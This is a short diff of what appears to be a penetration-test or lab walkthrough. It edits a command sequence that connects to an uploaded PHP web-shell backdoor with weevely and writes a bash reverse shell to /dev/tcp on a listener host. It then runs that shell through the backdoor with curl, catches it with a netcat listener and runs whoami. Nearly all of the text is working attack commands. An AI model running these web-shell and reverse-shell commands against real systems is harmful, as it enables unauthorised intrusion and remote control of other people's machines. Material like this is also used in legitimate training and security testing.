@@ -49,8 +49,10 @@ ls /
 weevely http://10.0.5.25/upload/sarah-backdoor2.php pass
 echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
 chmod 777 sarah-script.sh
-curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh"  
+^C
+curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
 nc -nlvp 4449
+whoami
 ```
 
 
